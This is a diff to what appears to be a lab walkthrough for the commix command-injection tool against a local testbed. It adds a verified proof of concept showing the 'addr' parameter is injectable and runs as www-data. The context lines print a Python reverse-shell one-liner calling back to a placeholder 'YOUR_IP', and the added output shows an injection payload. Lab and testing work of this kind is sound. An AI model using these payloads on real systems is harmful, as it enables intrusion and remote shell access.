@@ -167,6 +167,22 @@ Example for Python reverse shell:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
 ```
 
+**PoC (verified against `http://localhost:8081`):** The GET `addr` parameter is the injection point.
+Swapping in a harmless `--os-cmd="id"` (in place of the reverse-shell payload, since capturing an
+actual callback needs a listener reachable from the target container, which this check does not
+have) confirms the injection point itself is real:
+
+```text
+[08:17:35] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
+  * Payload: MUD;echo WYNGOW$((95+5))$(echo WYNGOW)WYNGOW;
+[08:17:35] [info] Executing operating system command: 'id'.
+execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+The `www-data` in the "Expected output" block below matches this - the page runs as `www-data`, so a
+reverse shell caught with a real listener would show the same user, but that final callback was not
+re-verified here.
+
 ---
 
 #### Step 4: Catch the reverse shell connection
